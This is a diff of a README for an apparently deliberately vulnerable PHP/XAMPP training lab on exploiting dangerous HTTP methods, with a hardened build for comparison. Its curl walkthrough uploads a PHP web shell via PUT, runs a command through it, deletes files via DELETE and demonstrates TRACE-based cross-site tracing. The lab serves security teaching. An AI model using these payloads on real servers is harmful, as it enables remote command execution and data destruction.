@@ -2,27 +2,70 @@
 
 **Hack to Learn. Learn to Defend.**
 
-A deliberately vulnerable PHP target for practising HTTP method exploitation on your own XAMPP
-instance. Companion to the NullTack article *Exploiting Dangerous HTTP Methods in Web Applications*.
+A deliberately vulnerable PHP/XAMPP target for practising **HTTP method exploitation**
+— uploading a web shell via `PUT`, unauthorised `DELETE`, Cross-Site Tracing via `TRACE`
+— then locking it all down with the included **hardened build**. Companion to the NullTack
+article *Exploiting Dangerous HTTP Methods in Web Applications* (see [`docs/`](docs/)).
 
-> **Authorised use only.** This app is insecure on purpose. Run it on `localhost` only.
-> The endpoint refuses any request that does not come from `127.0.0.1` / `::1`. Never expose it.
+> ⚠️ **Authorised use only.** This app is insecure *by design*. Run it on `localhost` / a
+> private lab network only. The endpoint refuses any request from a public IP. Never deploy it
+> anywhere reachable by others. You attack **your own** instance.
+
+**Author:** Anmar (AnmaR) · **NullTack** — nulltack.com
+**Tested on:** Kali Linux, PHP 8.4 — all six tasks pass; Nmap `http-methods` flags PUT/DELETE/TRACE/PATCH.
 
 ---
 
 ## Install (XAMPP)
 
-1. Copy the whole `nulltack-http-methods-lab` folder into XAMPP's web root:
-   - Windows: `C:\xampp\htdocs\`
-   - macOS: `/Applications/XAMPP/htdocs/`
-   - Linux: `/opt/lampp/htdocs/`
-2. Start **Apache** from the XAMPP control panel.
+1. Copy the `nulltack-http-methods-lab` folder into your web root:
+   - Windows: `C:\xampp\htdocs\` · macOS: `/Applications/XAMPP/htdocs/` · Linux: `/opt/lampp/htdocs/`
+2. Start **Apache**.
 3. Open `http://localhost/nulltack-http-methods-lab/`.
 
-No database is needed. PHP 7.4+ or 8.x.
+No database needed. PHP 7.4+ / 8.x. Quick run without XAMPP: `php -S 0.0.0.0:8000` from the parent folder.
 
-If `.htaccess` is ignored, enable `AllowOverride All` for `htdocs` in `httpd.conf`, or rely on the
-built-in application-level handling in `api.php` (it works without `.htaccess`).
+---
+
+## Using Burp Suite
+
+The target answers loopback **and** private LAN/VM ranges (`10.x`, `172.16–31.x`, `192.168.x`),
+so you can proxy through Burp whether the app runs on `localhost` or in a VM. Public IPs are refused.
+
+1. Proxy your browser (or `curl -x http://127.0.0.1:8080`) through Burp at `127.0.0.1:8080`.
+2. Add `http://<TARGET_IP>/nulltack-http-methods-lab/` to **Target → Scope**.
+3. Intercept a `GET`, then **right-click → Change request method** to switch it to PUT / DELETE / OPTIONS / TRACE.
+4. Send to **Repeater** (`Ctrl+R`) to edit the body and resource name and replay.
+
+Name the resource either way: path form `PUT /api.php/shell.php` **or** query form `PUT /api.php?r=shell.php`
+(use the query form if XAMPP ignores `AcceptPathInfo`).
+
+---
+
+## Quick walkthrough
+
+```bash
+B=http://<TARGET_IP>/nulltack-http-methods-lab
+
+# 1. Enumerate
+curl -i -X OPTIONS $B/api.php/test
+
+# 2. PUT a web shell, then run a command
+curl -i -X PUT --data '<?php echo shell_exec($_GET["c"]); ?>' $B/api.php/shell.php
+curl "$B/uploads/shell.php?c=whoami"
+
+# 3. DELETE a resource
+curl -i -X PUT --data 'victim' $B/api.php/report.txt
+curl -i -X DELETE $B/api.php/report.txt
+
+# 4. TRACE / XST
+curl -i -X TRACE -H "X-Secret: xst" $B/api.php/
+
+# 5. Reset the lab
+curl $B/reset.php
+```
+
+Then repeat 2–4 against `hardened/index.php` and watch them return **405**.
 
 ---
 
@@ -30,57 +73,13 @@ built-in application-level handling in `api.php` (it works without `.htaccess`).
 
 | Path | Role |
 |---|---|
-| `index.php` | Branded dashboard, enabled-method table, and the six graded tasks |
-| `api.php` | **Vulnerable** endpoint — PUT/DELETE/OPTIONS/TRACE/POST/GET |
+| `index.php` | Branded dashboard, enabled-method table, the six graded tasks |
+| `api.php` | **Vulnerable** endpoint — PUT / DELETE / OPTIONS / TRACE / POST / GET |
+| `_guard.php` | Lab safety guard — answers loopback + private ranges only |
 | `uploads/` | Sandbox where PUT/POST write (web shells land here) |
 | `reset.php` | Clears `/uploads` to re-run the lab clean |
 | `hardened/` | The fixed build + the exact Apache/Nginx config that closes each hole |
-| `.htaccess` | The insecure config students exploit |
-
----
-
-## Using Burp Suite
-
-The target answers loopback **and** private LAN/VM addresses (`10.x`, `172.16–31.x`,
-`192.168.x`), so you can proxy through Burp whether the app runs on `localhost` or in a VM.
-Public addresses are refused — the app never leaves your lab.
-
-1. Proxy your browser (or `curl -x http://127.0.0.1:8080`) through Burp at `127.0.0.1:8080`.
-2. Add `http://<TARGET_IP>/nulltack-http-methods-lab/` to **Target → Scope**.
-3. Intercept a normal `GET`, then **right-click → Change request method** to switch it to
-   PUT / DELETE / OPTIONS / TRACE.
-4. Send to **Repeater** (`Ctrl+R`) to edit the body and resource name and replay.
-
-Name the resource either way — pick whichever is easier to edit in Repeater:
-
-- Path form: `PUT /nulltack-http-methods-lab/api.php/shell.php`
-- Query form: `PUT /nulltack-http-methods-lab/api.php?r=shell.php` (use this if XAMPP ignores `AcceptPathInfo`)
-
----
-
-## Quick walkthrough
-
-```bash
-# 1. Enumerate
-curl -i -X OPTIONS http://localhost/nulltack-http-methods-lab/api.php/test
-
-# 2. PUT a web shell, then run a command
-curl -i -X PUT --data '<?php echo shell_exec($_GET["c"]); ?>' \
-  http://localhost/nulltack-http-methods-lab/api.php/shell.php
-curl "http://localhost/nulltack-http-methods-lab/uploads/shell.php?c=whoami"
-
-# 3. DELETE a resource
-curl -i -X PUT --data 'victim' http://localhost/nulltack-http-methods-lab/api.php/report.txt
-curl -i -X DELETE http://localhost/nulltack-http-methods-lab/api.php/report.txt
-
-# 4. TRACE / XST
-curl -i -X TRACE -H "X-Secret: nulltack-xst" http://localhost/nulltack-http-methods-lab/api.php/
-
-# 5. Reset
-curl http://localhost/nulltack-http-methods-lab/reset.php
-```
-
-Then repeat 2–4 against `hardened/index.php` and watch them fail with `405`.
+| `docs/` | The source article and the instructor worksheet |
 
 ---
 
@@ -96,6 +95,9 @@ Then repeat 2–4 against `hardened/index.php` and watch them fail with `405`.
 | 6 — Harden it | 10 |
 | **Total** | **100** |
 
+Full worksheet: [`docs/worksheet.md`](docs/worksheet.md).
+
 ---
 
-© 2026 NullTack — nulltack.com · For authorised use only
+Created by **Anmar (AnmaR)** for **NullTack**.
+© 2026 NullTack — nulltack.com · For authorised use only.
